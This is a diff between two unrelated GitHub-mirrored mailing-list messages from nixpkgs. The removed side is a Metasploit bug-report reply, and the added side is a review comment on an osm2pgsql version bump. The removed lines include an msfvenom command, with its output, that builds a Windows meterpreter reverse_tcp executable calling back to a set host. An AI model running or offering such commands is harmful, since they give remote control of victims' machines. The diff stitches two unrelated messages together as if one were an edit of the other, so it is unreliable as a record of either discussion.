@@ -1,26 +1,27 @@
-From: "makefu" <makefu@users.noreply.github.com>
+From: "das-g" <das-g@users.noreply.github.com>
 To: nixpkgs@nixlore.dev
-Subject: Re: Metasploit: msfvenom - Error: unloadable payload
-Date: Thu, 21 Sep 2023 21:18:52 +0000
-Message-ID: <256419.c1730316084@nixpkgs.nixlore.dev>
-In-Reply-To: <256419@nixpkgs.nixlore.dev>
-References: <256419@nixpkgs.nixlore.dev>
+Subject: =?utf-8?q?Re:_[PATCH_0/1]_osm2pgsql:_1.9.0_=E2=86=92_1.9.2?=
+Date: Thu, 21 Sep 2023 21:32:51 +0000
+Message-ID: <256375.rc1333624557@nixpkgs.nixlore.dev>
+In-Reply-To: <256375.patch.e2e53d45437d@nixpkgs.nixlore.dev>
+References: <256375@nixpkgs.nixlore.dev> <256375.patch.e2e53d45437d@nixpkgs.nixlore.dev>
 List-Id: <nixpkgs.nixlore.dev>
-X-GitHub-URL: https://github.com/NixOS/nixpkgs/issues/256419#issuecomment-1730316084
-X-GitHub-Login: makefu
+X-GitHub-URL: https://github.com/NixOS/nixpkgs/pull/256375#discussion_r1333624557
+X-GitHub-Login: das-g
 MIME-Version: 1.0
 Content-Type: text/plain; charset=UTF-8
 Content-Transfer-Encoding: 8bit
 
-for me the code in your "expected behavior" results in this:
-```
-~ nix-shell -p metasploit
-[nix-shell:~]$ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.15.62 -f exe -o payload.exe
-[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
-[-] No arch selected, selecting arch: x64 from the payload
-No encoder specified, outputting raw payload
-Payload size: 510 bytes
-Final size of exe file: 7168 bytes
-Saved as: payload.exe
+> diff --git a/pkgs/tools/misc/osm2pgsql/default.nix b/pkgs/tools/misc/osm2pgsql/default.nix
+> @@ -21,13 +21,13 @@
+> [...]
+>  stdenv.mkDerivation (finalAttrs: {
+>    pname = "osm2pgsql";
+> -  version = "1.9.0";
+> +  version = "1.9.2";
+>  
+>    src = fetchFromGitHub {
+> -    owner = "openstreetmap";
+> +    owner = "osm2pgsql-dev";
 
-```
+Should osm2pgsql blog post [New Github Organisation](https://osm2pgsql.org/news/2023/09/20/new-github-organisation.html) maybe be mentioned in the commit message or at least in the PR description?
